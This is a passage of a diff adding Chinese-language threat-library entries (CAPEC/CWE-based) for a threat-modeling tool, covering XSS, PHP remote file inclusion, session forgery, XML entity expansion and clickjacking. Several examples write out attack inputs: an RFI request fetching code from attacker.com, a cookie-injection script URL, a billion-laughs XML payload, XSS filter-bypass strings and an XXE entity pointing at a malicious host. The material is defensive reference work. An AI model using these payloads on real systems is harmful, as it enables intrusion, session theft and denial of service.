+    "description": "在脚本中嵌入脚本",
+    "details": "此类攻击利用允许远程主机执行脚本的程序漏洞。攻击者将其恶意脚本嵌入目标软件将要执行的其他脚本中，从而实现攻击。如果攻击者能够将恶意脚本注入可能被执行的脚本中，就可以对 Web 服务器的本地环境（如 DMZ 网络）、后端资源以及其他主机执行攻击。随着许多中间设备（如 Web 应用防火墙、网络设备、甚至带 JVM 的打印机）也支持脚本执行，攻击面进一步扩大。由于此攻击模式涉及脚本嵌套执行，攻击者通常需要具有写入或上传脚本的权限。此外，客户端脚本（如 JavaScript 或 Ajax）也可能成为攻击媒介。",
+    "Likelihood Of Attack": "High",
+    "severity": "High",
+    "condition": "target.controls.validatesInput is False or target.controls.sanitizesInput is False or target.controls.hasAccessControl is False",
+    "prerequisites": "目标软件必须能够执行脚本，同时攻击者必须具有写入或上传脚本的权限。",
+    "mitigations": "使用不支持客户端脚本的浏览器技术。强制执行严格的类型、字符集和编码检查。服务器端开发者不应通过 XHR 或其他方式代理远程内容；如果服务器作为 HTTP 代理，客户端无法判断内容来源。确保所有返回给客户端的内容都经过符合安全规范的过滤。对所有远程内容进行输入和输出验证。禁用客户端脚本语言，例如 JavaScript。为特定主机实施会话令牌。及时安装补丁（XSS 漏洞通常通过补丁修复）。限制脚本执行权限，例如使用 chroot 等方式确保脚本在受限环境下运行。",
+    "example": "Ajax 使 Web 应用能够在浏览器中提供高度交互功能，如地图缩放、动态界面等。然而客户端 JavaScript 的安全性较弱，使其易被 XSS 或其他客户端漏洞利用。Ajax 的特点是与服务器频繁交互，一个缩放动作可能触发数十次请求，使攻击者能够更高效地进行探测。例如，一个嵌入 IMG 标签的 JavaScript（如 <IMG SRC=javascript:alert('XSS')>）可以在每次用户操作时探测不同的本地地址、目录或配置文件。此外，攻击者还可以通过在 ~/.bash_profile 或 ~/.bashrc 中插入恶意脚本，获得持久化执行能力，每次用户登录或打开新 shell 时都会自动执行。",
+    "references": "https://capec.mitre.org/data/definitions/19.html, http://cwe.mitre.org/data/definitions/284.html"
+  },
+  {
+    "SID": "INP16",
+    "target": [
+      "Server"
+    ],
+    "description": "PHP 远程文件包含（Remote File Inclusion）",
+    "details": "攻击者通过不安全的 PHP 运行环境设置以及未正确过滤的 include/require 调用，实现加载并执行远程文件中的任意代码。攻击者能够控制 include/require 的部分参数，将其指向任意可访问的远程文件，从而让应用执行其恶意代码，最终劫持目标应用。",
+    "Likelihood Of Attack": "High",
+    "severity": "High",
+    "condition": "target.controls.validatesInput is False",
+    "prerequisites": "目标应用服务器必须允许 include、require 等 PHP 指令包含远程文件。攻击者必须能够向目标 Web 应用发起 HTTP 请求。",
+    "mitigations": "实现：对所有远程及用户生成内容执行输入验证。实现：仅允许包含经过验证的文件（白名单）。实现：使用间接引用代替直接文件名参数。配置：确保 PHP 指令不可包含远程脚本（如禁止 allow_url_include）。",
+    "example": "攻击者控制一个 PHP 脚本，例如 http://attacker.com/rfi.txt（使用 txt 扩展以避免直接在攻击者服务器执行）。目标应用存在如下远程文件包含漏洞：include($_GET['filename'] . '.txt')。攻击者发送请求 http://example.com/file.php?filename=http://attacker.com/rfi，PHP 运行时将下载该脚本并在本地上下文中执行，从而执行攻击者的恶意代码。",
+    "references": "https://capec.mitre.org/data/definitions/193.html, http://cwe.mitre.org/data/definitions/98.html, http://cwe.mitre.org/data/definitions/80.html, http://cwe.mitre.org/data/definitions/714.html"
+  },
+  {
+    "SID": "AA02",
+    "target": [
+      "Server",
+      "Process"
+    ],
+    "description": "主体伪造 / 伪装身份主体（Principal Spoof）",
+    "details": "主体伪装是一种身份伪装攻击形式，攻击者在交互中伪装成另一名真实人员。攻击者通常通过构造看似来自他人的消息（书面、口头或视觉）来实现该目的。网络钓鱼（Phishing）和域名欺骗（Pharming）攻击就是典型案例，通过伪造可信来源的外观来骗取敏感信息。主体伪装并不依赖窃取或伪造的身份凭证，而是完全依赖消息的外观和内容来冒充身份。主体伪装的后果与身份伪装类似，例如权限提升或对活动与数据的错误归属。同样，身份伪装中使用的技术（如伪造消息、拦截并重放或修改消息）也适用于主体伪装。由于主体伪装专注于冒充“人”，社会工程既可以作为攻击技巧（通过操纵他人观点支持虚假身份），也可能作为攻击结果（诱导他人相信伪造的身份并执行操作）。",
+    "Likelihood Of Attack": "",
+    "severity": "Medium",
+    "condition": "target.controls.authenticatesSource is False",
+    "prerequisites": "目标必须将数据或操作与特定人员身份关联，并且攻击者必须能够在不被发现的情况下修改该身份标识。",
+    "mitigations": "采用强健的身份认证机制（例如多因素认证）。",
+    "example": "攻击者可伪造看似来自他人的消息，或使用被盗用/伪造的认证凭证以冒充其他主体。",
+    "references": "https://capec.mitre.org/data/definitions/195.html"
+  },
+  {
+    "SID": "CR04",
+    "target": [
+      "Server"
+    ],
+    "description": "会话凭证伪造攻击",
+    "details": "攻击者创建虚假但有效的会话凭证，以获取或劫持对服务的访问。会话凭证允许用户在初次认证后持续标识自身，而无需在每次请求中重新发送用户名与密码。如果攻击者能够伪造合法会话凭证，则可能绕过认证流程，或利用其他用户的会话进行操作。此攻击不同于会话固定攻击或会话劫持攻击，那两类攻击利用的是现有或历史凭证；而在伪造攻击中，攻击者必须自行构造凭证，尽管可能基于已观察到的凭证特征。",
+    "Likelihood Of Attack": "Medium",
+    "severity": "Medium",
+    "condition": "target.usesSessionTokens is True and target.controls.implementsNonce is False",
+    "prerequisites": "目标应用必须使用会话凭证来标识合法用户。会话标识在权限级别变化时不发生变化。会话标识可预测或易被推测。",
+    "mitigations": "实现：使用难以猜测或暴力破解的会话 ID。攻击者常依靠穷举或猜测会话 ID，因此提高随机性可降低风险。实现：当权限级别改变时重新生成并销毁旧会话 ID，以防止会话固定攻击，即使用户访问了攻击者设置的固定会话 ID 页面，也会生成新的 ID。",
+    "example": "本例中攻击者使用客户端脚本在受害者浏览器中设置会话 ID。示例代码 document.cookie=sessionid=0123456789 通过构造 URL，将伪造会话凭证植入受害者浏览器：http://www.example.com/<script>document.cookie=sessionid=0123456789;</script>。另一示例是在 URL 参数中包含会话 ID：http://www.example.com/index.php/sessionid=0123456789。一旦受害者点击链接，攻击者即可绕过认证或利用受害者会话进行操作。",
+    "references": "https://capec.mitre.org/data/definitions/196.html, http://cwe.mitre.org/data/definitions/384.html, http://cwe.mitre.org/data/definitions/664.html"
+  },
+  {
+    "SID": "DO04",
+    "target": [
+      "Dataflow"
+    ],
+    "description": "XML 实体扩展攻击 / Billion Laughs 攻击",
+    "details": "攻击者向目标应用提交一个 XML 文档，其中包含嵌套实体扩展，从而生成一个巨大的 XML 输出。XML 允许定义类似宏的结构以简化文档构造，但这种能力也可能被滥用，导致处理 XML 的 CPU 与内存消耗呈指数级增长。即使只有少量嵌套实体，也能导致极大的资源消耗。",
+    "Likelihood Of Attack": "High",
+    "severity": "Medium",
+    "condition": "any(d.format == 'XML' for d in target.data) and target.handlesResources is False",
+    "prerequisites": "目标必须接收 XML 输入，并且未对实体扩展设定上限，或设定的上限大到不足以阻止大量资源消耗。",
+    "mitigations": "设计：使用限制实体扩展的库或模板，对非法扩展抛出异常。实现：完全禁用 XML 解析中的内联 DTD。如果必须使用 DTD，则应执行标准化、过滤和白名单机制，并使用可检测来自不受信任来源实体扩展的解析方式。",
+    "example": "最常见的示例是“十亿次大笑（billion laughs）攻击”。例如：<?xml version=1.0?><!DOCTYPE lolz [<!ENTITY lol \"lol\"><!ENTITY lol2 \"&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;\"> …]> <lolz>&lol9;</lolz> 该 XML 在 DTD 中定义了多层嵌套实体，每一层都进行十倍扩展，可将几 KB 的 XML 膨胀为数 GB 的数据。继续嵌套更多实体甚至可导致 TB 级膨胀，从而耗尽资源、导致应用崩溃，或在极端情况下触发缓冲区溢出执行任意代码。",
+    "references": "https://capec.mitre.org/data/definitions/197.html, http://cwe.mitre.org/data/definitions/400.html, http://cwe.mitre.org/data/definitions/770.html"
+  },
+  {
+    "SID": "DS04",
+    "target": [
+      "Server"
+    ],
+    "description": "针对错误页面的 XSS 攻击",
+    "details": "攻击者向第三方 Web 服务器发送一个恶意构造的链接或请求，该请求既包含格式错误的数据，也包含攻击代码。服务器在生成错误页面时会将该恶意内容回显到错误信息中，使其被浏览器解释为可执行代码。受害者执行该请求后，会收到带有恶意代码的错误页面，从而触发 XSS。由于错误页面看起来来自可信第三方服务器，受害者更容易受骗，导致代码执行或敏感数据泄露（例如 session cookie）。",
+    "Likelihood Of Attack": "",
+    "severity": "Medium",
+    "condition": "target.controls.encodesOutput is False or target.controls.validatesInput is False or target.controls.sanitizesInput is False",
+    "prerequisites": "第三方 Web 服务器在生成错误页面时未充分过滤输入。攻击者必须诱使受害者访问其构造的恶意请求。",
+    "mitigations": "设计：使用能最小化未过滤输入的库与模板。实现：对所有用于错误页面的输入进行标准化、过滤与白名单处理。实现：受害者应配置浏览器以减少来自不受信任来源的活动内容。",
+    "example": "第三方 Web 服务器未能正确过滤错误页面中的输入内容。攻击者利用这一点，将恶意数据构造到错误信息中，从而在受害者浏览器中执行。",
+    "references": "https://capec.mitre.org/data/definitions/198.html, http://cwe.mitre.org/data/definitions/81.html"
+  },
+  {
+    "SID": "SC04",
+    "target": [
+      "Server"
+    ],
+    "description": "使用替代语法的 XSS 绕过攻击",
+    "details": "攻击者使用关键字或命令的替代写法，使其行为与原写法相同，但能够绕过过滤。例如许多浏览器将脚本关键字视为大小写不敏感，如果过滤器没有将输入统一成一致的大小写，则攻击者可使用如 Script、ScRiPt 等变体绕过检查。攻击者还可能利用替代编码、元字符污染或渲染引擎最终会忽略的实体表示，从而执行本应被禁止的脚本。",
+    "Likelihood Of Attack": "High",
+    "severity": "High",
+    "condition": "target.controls.sanitizesInput is False or target.controls.validatesInput is False or target.controls.encodesOutput is False",
+    "prerequisites": "目标客户端软件必须允许执行脚本（如 JavaScript）。",
+    "mitigations": "设计：使用不允许客户端脚本的浏览器技术。设计：强制严格的类型、字符与编码检查。实现：确保所有发送给客户端的内容均符合安全规范。实现：确保所有来自客户端的输入编码一致；若不一致，服务器必须先进行规范化。实现：对所有远程内容（包括用户生成内容）进行输入验证。实现：对输出给客户端的所有内容进行输出过滤。实现：在浏览器中禁用 JavaScript 等脚本语言。实现：及时更新补丁以修复浏览器、Web 服务器及插件技术中的 XSS 漏洞。",
+    "example": "攻击者希望在受害者浏览器中执行脚本，而目标应用使用正则表达式过滤，如 ((?i)script)，并将匹配内容替换为空字符串。攻击者构造特殊 payload，如 <scriscriptpt>alert(1)</scscriptript>，在过滤后仍具有可执行的脚本效果。在另一个例子中，过滤器使用 ((\\w+)s*(.*)|alert|eval|function|document)，攻击者使用 this 绕过过滤，而其运行效果与 alert(1) 完全相同。攻击者也可能使用非字母数字的 XSS 载荷，例如复杂符号表达式，浏览器会将其解析为与 alert(1) 等效的执行结果。",
+    "references": "https://capec.mitre.org/data/definitions/199.html, http://cwe.mitre.org/data/definitions/87.html"
+  },
+  {
+  "SID": "CR05",
+  "target": ["Server", "Datastore"],
+  "description": "加密暴力破解",
+  "details": "攻击者在掌握密文及其使用的加密算法的前提下，通过对整个密钥空间进行穷举搜索，以找到能够成功解密密文并恢复明文的密钥。",
+  "Likelihood Of Attack": "Low",
+  "severity": "Low",
+  "condition": "target.controls.usesEncryptionAlgorithm != 'RSA' and target.controls.usesEncryptionAlgorithm != 'AES'",
+  "prerequisites": "已知密文；加密算法及密钥长度已知。",
+  "mitigations": "采用业内公认的安全加密算法及推荐的密钥长度。密钥长度应根据数据敏感性和所需保密时间选择。理论上，穷举密钥空间的攻击最终都可能成功，因此目标是实现计算安全性。需要考虑摩尔定律带来的计算能力增长。",
+  "example": "在 1997 年的原始 DES 破解挑战中，分布式计算被用于暴力破解加密密钥并解密密文。每台机器负责尝试各自分配的密钥空间，最终在 96 天内成功还原明文。",
+  "references": "https://capec.mitre.org/data/definitions/20.html, http://cwe.mitre.org/data/definitions/326.html, http://cwe.mitre.org/data/definitions/327.html, http://cwe.mitre.org/data/definitions/693.html, http://cwe.mitre.org/data/definitions/719.html"
+},
+  {
+    "SID": "AC08",
+    "target": ["Server"],
+    "description": "篡改注册表信息",
+    "details": "对手利用授权机制薄弱的漏洞来修改注册表内容（如 Windows Registry、Mac plist 或应用级注册表）。通过编辑注册表信息，攻击者可以隐藏自身活动的痕迹或删除妨碍攻击的配置项。许多应用依赖注册表存储关键的配置与服务信息，因此篡改注册表值可能影响单个服务（如计费、授权或身份伪造），甚至改变整个应用的行为。在某些情况下，修改注册表是其他攻击（如路径遍历或缓冲区溢出）的前置步骤，但由于注册表值的长期有效性，该攻击本身也可能构成独立威胁。",
+    "Likelihood Of Attack": "",
+    "severity": "Medium",
+    "condition": "target.controls.hasAccessControl is False",
+    "prerequisites": "目标应用必须依赖保存在注册表中的关键数据。攻击者必须具备权限提升能力，以管理员权限或通过远程访问工具（能够通过 API 修改注册表）来编辑注册表内容。",
+    "mitigations": "正确设置注册表项的访问权限，防止普通用户修改关键键值。实施多层防御策略以阻止未授权用户访问系统。通过白名单机制加强应用程序的识别、审计和阻断，避免冗余应用或配置在注册表中留下可被攻击者利用的入口。",
+    "example": "攻击者可能在发起路径遍历攻击前修改注册表（注入相对路径标记），或在进行缓冲区溢出攻击前，将某项注册表值扩展到超出应用程序可处理的大小。",
+    "references": "https://capec.mitre.org/data/definitions/203.html, http://cwe.mitre.org/data/definitions/15.html"
+  },
+  {
+    "SID": "DS05",
+    "target": ["Server"],
+    "description": "从缓存中提取敏感数据",
+    "details": "攻击者检查目标应用的缓存以获取敏感信息。许多需要频繁与远程交互或进行高强度计算的应用会使用缓存提升性能。然而，如果敏感信息被计算或接收后写入缓存且未得到妥善保护，攻击者可能直接浏览缓存内容并提取这些信息，从而导致敏感数据泄露。",
+    "severity": "Medium",
+    "condition": "target.usesCache is True",
+    "prerequisites": "目标应用将敏感信息存储于缓存中；缓存缺乏足够的访问控制以防止攻击者访问。",
+    "mitigations": "移除应用运行不需要的敏感信息，避免其被存储于缓存中。",
+    "example": "攻击者通过常规交互或发送语法错误/异常的数据包来探测目标，以诱导应用返回可能包含敏感信息的响应。最终，攻击者能利用这些响应推断应用的安全策略、配置或潜在漏洞。",
+    "references": "https://capec.mitre.org/data/definitions/204.html, http://cwe.mitre.org/data/definitions/524.html, http://cwe.mitre.org/data/definitions/311.html"
+  },
+  {
+    "SID": "SC05",
+    "target": ["Server"],
+    "description": "移除重要的客户端功能",
+    "details": "攻击者移除或禁用客户端中服务器默认依赖的关键功能。许多客户端程序包含服务器认为可信的逻辑（如过滤危险内容、价格计算、身份验证逻辑）。如果攻击者能够绕过或移除这些功能，服务器仍基于错误假设处理其请求，从而导致多种攻击。例如，攻击者可以向服务器发送未过滤的恶意内容、操控价格计算，或获得未经授权的访问。",
+    "Likelihood Of Attack": "Medium",
+    "severity": "High",
+    "condition": "target.controls.providesIntegrity is False or target.controls.usesCodeSigning is False",
+    "prerequisites": "服务器必须依赖客户端执行关键的安全或业务逻辑，并且无法检测客户端是否绕过这些逻辑。例如，服务器假设客户端会过滤恶意内容或执行正确的价格计算。与此同时，服务器未能发现客户端未遵循这些假设的情况。",
+    "mitigations": "设计：任何在客户端执行的安全检查都必须在服务器端同步验证。设计：在可能情况下，对客户端应用启用完整性保护（如代码签名）。设计：使用代码混淆等技术，增加逆向工程客户端的难度。",
+    "example": "攻击者反编译一个 Java 程序并定位许可证验证逻辑，将许可证检查的分支全部改写为返回 TRUE，再重新编译并部署；攻击者通过遍历网站导航了解 Servlet 映射规则，并直接访问本应由权限控制器保护的受限功能；攻击者反编译 Java 程序并绕过授权判断后重新部署修改后的二进制文件。",
+    "references": "http://cwe.mitre.org/data/definitions/602.html"
+  },
+  {
+    "SID": "INP17",
+    "target": ["Server"],
+    "description": "利用 MIME 类型不匹配的 XSS",
+    "details": "对手创建一个包含脚本内容的文件，但为其设置了一个不会预期执行脚本的 MIME 类型。然后诱导受害者访问一个会返回该文件的 URL。部分浏览器会检测文件声明的 MIME 类型与实际内容类型不一致，并自动根据真实内容类型选择解释器。如果浏览器在执行此切换之前未启用脚本过滤机制，则攻击者的脚本可能会在受害者浏览器中无过滤执行，从而窃取 Cookie 或运行任意脚本。",
+    "Likelihood Of Attack": "Medium",
+    "severity": "Medium",
+    "condition": "target.controls.validatesContentType is False or target.controls.invokesScriptFilters is False",
+    "prerequisites": "受害者必须访问一个伪装为非可执行文件、但实际包含脚本的恶意链接。受害者的浏览器必须具备 MIME 类型嗅探行为，并在未过滤内容的情况下自动使用脚本解释器加载该文件。",
+    "mitigations": "设计：浏览器必须在决定使用何种脚本解释器之前，使用脚本过滤机制验证文件声明的 MIME 类型与真实内容类型是否一致。",
+    "example": "例如，攻击者将 MIME 类型声明为 text/plain，而内容实际为 text/javascript 或 text/html。由于 text/plain 不包含脚本，过滤器可能不会启用，但浏览器最终会识别真实类型并执行脚本。另一示例中，HTML 中的 img 标签引用某个可渲染文件，但其扩展名和 MIME 类型伪装成图片类型，而文件内容为 JavaScript/HTML，导致脚本执行。如果浏览器默认认为 img 标签引用的内容不需要脚本过滤，则会绕过防护。",
+    "references": "http://cwe.mitre.org/data/definitions/79.html, http://cwe.mitre.org/data/definitions/20.html, http://cwe.mitre.org/data/definitions/646.html"
+  },
+  {
+    "SID": "AA03",
+    "target": ["Server"],
+    "description": "滥用可信凭证",
+    "details": "攻击针对会话 ID、资源 ID 等标识符，利用部分软件在接收用户输入时未验证其真实性的弱点。例如，在某些消息队列系统中，请求者通过开放通道（如匿名 FTP）提交消息，系统依据消息中的组或角色信息执行授权，但并未验证消息或其来源是否真实可信。许多服务端流程受到此类攻击的影响，尤其是服务器之间的通信未从安全角度设计，或因位于防火墙内而被错误信任。类似地，使用弱身份表示机制（可预测或可伪造的数字身份）的系统也很脆弱。攻击者可利用弱随机数、明文传输、缺少签名或配置泄露等方式伪造身份标识符，从而突破认证、授权与审计控制。",
+    "Likelihood Of Attack": "High",
+    "severity": "High",
+    "condition": "target.controls.providesIntegrity is False or target.controls.authenticatesSource is False or target.controls.usesStrongSessionIdentifiers is False",
+    "prerequisites": "服务器依赖弱会话标识符或未验证其真实性的机制。",
+    "mitigations": "设计：使用强健的联合身份机制（如 SAML）对身份令牌进行加密与签名传输。实现：使用高熵、符合行业标准的会话密钥生成机制。实现：若会话 ID 用作认证凭证，应按认证凭证等级保护，包括传输与存储安全。实现：通过加密或签名保护会话 ID，以防嗅探泄露。设计：使用强随机且在传输与静态存储状态均受保护的会话标识符。实现：启用会话超时策略，例如 20 分钟不活动即过期，并在重新登录时生成新的会话标识符。实现：运行时验证所有会话 ID 的真实性。",
+    "example": "Web 应用等瘦客户端场景尤其容易遭受会话 ID 攻击，因为服务器必须依赖客户端返回的会话标识符维持状态。一旦会话键被获取，攻击者即可完全假冒用户。攻击方式包括：1）暴力枚举，通过反复尝试可能的 session-ID=1234 类简短标识符；2）网络嗅探，通过 Wireshark 等工具捕获未保护的会话令牌并使用它们访问系统。",
+    "references": "https://capec.mitre.org/data/definitions/21.html, http://cwe.mitre.org/data/definitions/290.html, http://cwe.mitre.org/data/definitions/346.html, http://cwe.mitre.org/data/definitions/664.html"
+  },
+  {
+    "SID": "AC09",
+    "target": ["Server"],
+    "description": "功能滥用",
+    "details": "攻击者利用应用中本来合法的功能，以产生负面的技术影响。攻击并未修改系统功能，而是以异常、过度或非预期的方式使用它们。例如过度调用某功能，或利用设计缺陷获取未授权的敏感数据。此类攻击依赖系统未对功能滥用进行充分限制。",
+    "Likelihood Of Attack": "Medium",
+    "severity": "Medium",
+    "condition": "target.controls.hasAccessControl is False or target.controls.authorizesSource is False",
+    "prerequisites": "攻击者能够直接与应用交互；系统缺乏足够的防护机制来阻止对授权功能的滥用。",
+    "mitigations": "开展全面的威胁建模，以识别、评估并缓解潜在威胁。该过程有助于发现那些看似正常但可能被滥用的功能。在设计安全特性时，应评估其是否可能被反向滥用，并预先加入防护措施。",
+    "example": "攻击者点击“忘记密码”，系统仅提供一个安全问题：用户第一只狗的名字，且没有尝试次数限制。攻击者尝试最常见的 100 个狗名，最终成功重置密码并获得访问权限。",
+    "references": "https://capec.mitre.org/data/definitions/212.html"
+  },
+  {
+    "SID": "INP18",
+    "target": ["Server"],
+    "description": "利用模糊测试与错误日志进行应用映射",
+    "details": "攻击者向目标应用发送随机、畸形或意外的输入，并观察应用的日志或错误信息。模糊测试旨在通过大量变异输入触发应用的异常行为。在本攻击模式中，攻击者借由分析日志与错误响应，推断应用配置或获取敏感信息。某些情况下，模糊测试还可能导致应用进入不稳定状态或崩溃。",
+    "Likelihood Of Attack": "High",
+    "severity": "Low",
+    "condition": "target.controls.sanitizesInput is False or target.controls.encodesOutput is False",
+    "prerequisites": "目标应用在处理输入前未充分过滤和验证。",
+    "mitigations": "设计：构建错误码字典，将错误信息替换为规范化的编码标识，避免暴露内部细节。设计：在框架层或应用层对输出进行统一编码处理。实现：混淆 HTTP 响应头字段，隐藏服务器信息。实现：自定义 404/500 等 HTTP 错误响应。实现：模糊化数据库错误信息，隐藏数据库类型。",
+    "example": "如下代码在用户名不存在时输出配置文件完整路径：$ConfigDir=/home/myprog/config; $uname=GetUserInput(username); if ($uname !~ /^\\w+$/) ExitError(Bad hacker!); $file=$ConfigDir/$uname.txt; if (!(-e $file)) ExitError(Error: $file does not exist); …… 若在 Web 环境中运行，攻击者可提交不存在的用户名，从错误信息中直接获取配置目录路径，进而用于路径遍历或符号链接攻击。",
+    "references": "https://capec.mitre.org/data/definitions/215.html, http://cwe.mitre.org/data/definitions/209.html, http://cwe.mitre.org/data/definitions/532.html"
+  },
+  {
+    "SID": "CR06",
+    "target": ["Dataflow"],
+    "description": "通信通道操控",
+    "details": "攻击者通过修改通信通道的设置或参数来破坏其安全性。这可能导致信息泄露、数据插入或删除，甚至进一步的系统入侵。例如，通过干扰加密会话、篡改消息结构或利用弱认证机制，攻击者可获取敏感数据或构造恶意流量。",
+    "Likelihood Of Attack": "Medium",
+    "severity": "High",
+    "condition": "(target.protocol != 'HTTPS' or target.usesVPN is False) and (target.controls.implementsAuthenticationScheme is False or target.controls.authorizesSource is False)",
+    "prerequisites": "目标应用必须依赖开放通信通道，并且该通道可被拦截或篡改（如存在中间人攻击的可能）。",
+    "mitigations": "对所有敏感通信进行加密，使用正确配置的加密机制。设计通信系统时，使每个消息/通道都绑定适当的认证与授权机制。",
+    "example": "攻击者利用 MITM 技术，实现针对 CBC 模式下链式 IV 的边界选定攻击，从 SSL 会话中获取明文 HTTP 头部，包括会话 ID、认证 Cookie 等敏感信息，进而进一步利用这些身份凭证。此外，还可能向通信流中注入数据，触发 CSRF、SQL 注入等二次攻击。",
+    "references": "https://capec.mitre.org/data/definitions/216.html"
+  },
+  {
+    "SID": "AC10",
+    "target": [
+      "Server"
+    ],
+    "description": "利用错误配置的 SSL",
+    "details": "攻击者利用配置不当的 SSL 通信机制，从而访问本应被加密保护的数据。除此之外，攻击者还可以向加密流中注入恶意指令或其他数据包，进一步危及客户端或服务器的安全。",
+    "Likelihood Of Attack": "Low",
+    "severity": "High",
+    "condition": "target.checkTLSVersion(target.inputs) and (not target.controls.implementsAuthenticationScheme or not target.controls.authorizesSource)",
+    "prerequisites": "能够访问客户端与服务器之间的通信流量。",
+    "mitigations": "通过安全的配置参数（如选择流加密/分组加密方式、将 SSL 会话超时时间设置为更短等）可降低影响。建议使用更新版本的 TLS（例如 TLS 1.1+），尽管部分客户端或服务器可能不支持较新版本。",
+    "example": "攻击者通过中间人技术，利用 CBC 模式下的链式初始化向量缺陷实施分块边界选择攻击，从而获取明文 HTTP 头部信息。这使其能够恢复会话 ID、认证 Cookie 以及其他敏感数据，并可能进一步发起如 CSRF、SQL 注入等攻击。",
+    "references": "https://capec.mitre.org/data/definitions/217.html, http://cwe.mitre.org/data/definitions/201.html"
+  },
+  {
+    "SID": "CR07",
+    "target": [
+      "Dataflow"
+    ],
+    "description": "XML 路由绕过攻击",
+    "details": "攻击者通过劫持或插入 XML 处理链中的中间节点，使该节点能够修改或重定向 XML 消息的处理路径。该攻击属于中间人攻击的一种形式。攻击者一旦控制中间节点，便可以将 XML 消息路由到任意系统，并篡改响应，使正常的处理链无法察觉到拦截行为，从而外泄或操控消息内容。",
+    "Likelihood Of Attack": "High",
+    "severity": "Medium",
+    "condition": "target.protocol == 'HTTP' and any(d.format == 'XML' for d in target.data)",
+    "prerequisites": "目标系统在处理 XML 内容时需要经过多个处理节点。",
+    "mitigations": "设计：限制请求可经过的中间节点数量，并要求所有节点之间使用启用双向认证的 SSL。实现：确保所有通信双方都使用双向认证的安全 SSL 连接。",
+    "example": "攻击者通过篡改 SOAP 消息头部中的路由路径字段，将恶意节点插入处理链，使 XML 消息先被转发到其控制的服务器，再伪造并返回处理结果，从而读取或操控内容。",
+    "references": "https://capec.mitre.org/data/definitions/219.html"
+  },
+  {
+    "SID": "AA04",
+    "target": [
+      "Server"
+    ],
+    "description": "利用服务器对客户端的信任",
+    "details": "此类攻击利用客户端/服务器通信中身份验证或数据完整性机制的缺陷。服务器通常会对客户端（或其认为的客户端）抱有隐性信任，攻击者可通过插入通信通道并伪装为合法客户端与服务器交互。此类攻击有多种变体，可实现身份伪造、数据投毒以及未授权操作。",
+    "Likelihood Of Attack": "High",
+    "severity": "High",
+    "condition": "target.controls.implementsServerSideValidation is False and (target.controls.providesIntegrity is False or target.controls.authorizesSource is False)",
+    "prerequisites": "服务器依赖客户端执行格式校验、合法性验证等安全检查，但未在服务器端进行再验证。",
+    "mitigations": "设计：对客户端请求或消息进行可靠的身份验证，拒绝匿名或未经认证的通信。设计：不要依赖客户端验证或编码来保证安全。设计：使用数字签名强化认证强度；使用双因素认证进一步提升安全性。实现：对所有来自远端的输入进行严格验证。",
+    "example": "许多 Web 应用依赖 JavaScript 进行客户端验证和格式化，但攻击者可绕过前端脚本，直接构造 HTTP 请求提交恶意数据，导致身份伪造或信息泄露。某些消息中间件依赖客户端提供的角色/权限信息进行授权，如果服务器不验证该信息，攻击者即可通过伪造权限字段实现权限提升。",
+    "references": "https://capec.mitre.org/data/definitions/22.html, http://cwe.mitre.org/data/definitions/287.html"
+  },
+  {
+    "SID": "CR08",
+    "target": [
+      "Dataflow"
+    ],
+    "description": "客户端-服务器协议操控",
+    "details": "攻击者利用客户端与服务器之间通信协议的缺陷，通过操控协议流程执行未预期的操作。若认证协议或数据交换协议存在弱点，攻击者可实现身份伪造、窃取敏感数据或篡改消息内容。支持多种协议的系统（尤其包含旧协议）更容易被利用，因为其中某些协议可能存在已知漏洞。",
+    "Likelihood Of Attack": "Medium",
+    "severity": "Medium",
+    "condition": "not target.controls.isEncrypted or target.tlsVersion < target.sink.minTLSVersion",
+    "prerequisites": "客户端或服务器使用的通信协议存在可被操控的弱点。",
+    "mitigations": "使用强健的身份验证协议，并弃用已知存在弱点的通信协议。",
+    "example": "攻击者可利用通信协议弱点实施中间人攻击，进而窃取敏感数据或伪装为合法客户端/服务器。",
+    "references": "https://capec.mitre.org/data/definitions/220.html, http://cwe.mitre.org/data/definitions/757.html"
+  },
+  {
+    "SID": "INP19",
+    "target": [
+      "Server"
+    ],
+    "description": "XML 外部实体（XXE）资源耗尽攻击",
+    "details": "攻击者利用 XML 的实体替换机制，将外部实体指向一个会消耗大量系统资源的 URI，从而导致拒绝服务。解析 XML 时，如果外部实体引用了巨大资源或恶意内容，服务器可能会卡顿、崩溃，甚至触发执行任意代码。",
+    "Likelihood Of Attack": "Low",
+    "severity": "Medium",
+    "condition": "target.usesXMLParser is False or target.controls.disablesDTD is False",
+    "prerequisites": "服务端实现允许解析包含 URI 的外部实体。",
+    "mitigations": "通过配置 XML 解析器禁用外部实体可有效缓解该风险。如果业务必须使用外部实体，可使用自定义 XmlResolver，设置请求超时、数据大小限制，并限制可访问的本地或远程资源类型。",
+    "example": "攻击者向服务器提交恶意 XML，其中包含引用超大文件的外部实体。解析器在解析该实体时会访问恶意 URI，导致服务器读取海量数据，从而引发资源耗尽：例如 `<!ENTITY detonate SYSTEM 'http://www.malicious-badguy.com/myhugefile.exe'>`。",
+    "references": "https://capec.mitre.org/data/definitions/221.html, http://cwe.mitre.org/data/definitions/611.html"
+  },
+  {
+    "SID": "INP20",
+    "target": [
+      "Process"
+    ],
+    "description": "iFrame 叠加覆盖攻击",
+    "details": "在 iFrame 叠加覆盖攻击中，受害者在与攻击者伪造的页面交互时，被诱骗无意中在另一个系统中执行敏感操作。当受害者已登录目标系统时访问攻击者构造的恶意页面，该页面会展示看似正常的界面，但其上方覆盖着一个透明的 iFrame，其中包含攻击者希望受害者触发的操作控件。受害者点击自己看到的按钮或界面元素时，实际上触发的是透明层中的恶意控件。攻击者因此可能诱导受害者执行高权限操作。核心问题在于：受害者认为自己点击的目标与实际被点击的目标完全不同。",
+    "Likelihood Of Attack": "Medium",
+    "severity": "High",
+    "condition": "target.controls.disablesiFrames is False",
+    "prerequisites": "受害者通过 Web UI（非厚客户端）访问目标应用。浏览器允许加载 iFrame。受害者使用支持可点击 UI 元素的现代浏览器。受害者在浏览器中保持目标系统的活动会话，并处于可执行敏感操作的界面状态。",
+    "mitigations": "配置：在浏览器中禁用 iFrame。操作：在与高权限系统保持会话时，不要使用同一浏览器访问未知网站，应先退出目标系统再执行其他操作。操作：如果使用 Firefox，可通过 NoScript 插件限制 iFrame。",
+    "example": "以下为真实的 iFrame 覆盖攻击案例：恶意页面在透明的 IFRAME 中嵌入 Twitter.com，并将状态消息字段预填为恶意页面自身的 URL。页面显示一个标有“Don't Click”的按钮，该按钮与 Twitter 的不可见“Update”按钮重叠。当用户点击按钮时，会在其 Twitter 主页中发布包含恶意链接的状态更新。",
